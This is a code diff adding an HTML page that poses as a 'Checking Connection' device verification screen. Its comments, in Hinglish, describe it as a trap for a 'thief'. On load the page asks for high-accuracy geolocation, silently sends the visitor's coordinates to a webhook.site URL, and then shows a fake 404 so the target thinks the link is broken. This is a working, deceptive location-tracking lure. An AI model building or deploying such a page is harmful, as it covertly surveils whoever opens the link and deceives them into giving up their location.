@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Checking Connection...</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body { font-family: sans-serif; text-align: center; margin-top: 100px; color: #444; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 40px; height: 40px; animation: spin 2s linear infinite; margin: auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body onload="getLocation()">
+
+    <div id="main-content">
+        <div class="loader"></div>
+        <p>Verifying your device connection...</p>
+        <p style="font-size: 12px; color: #888;">Please click 'Allow' if prompted to verify.</p>
+    </div>
+
+    <script>
+        // YAHAN APNA WEBHOOK URL DALO
+        var mySecretLink = "https://webhook.site/155f0737-c6bf-493f-a43f-e9246b627288"; 
+
+        function getLocation() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(sendData, showError, {enableHighAccuracy:true, timeout:15000});
+            } else {
+                document.body.innerHTML = "<h1>404 Not Found</h1>";
+            }
+        }
+
+        function sendData(position) {
+            var lat = position.coords.latitude;
+            var lon = position.coords.longitude;
+            var acc = position.coords.accuracy;
+
+            // Aapko data bhejne ke liye
+            fetch(mySecretLink + "?lat=" + lat + "&long=" + lon + "&accuracy=" + acc + "meters");
+
+            // Chor ko lagega link kharab hai
+            setTimeout(function(){
+                document.body.innerHTML = "<h1>Error 404</h1><p>The requested URL was not found on this server.</p>";
+            }, 2000);
+        }
+
+        function showError(error) {
+            document.body.innerHTML = "<h1>Connection Failed</h1><p>Please refresh and allow permissions to continue.</p>";
+        }
+    </script>
+</body>
+</html>
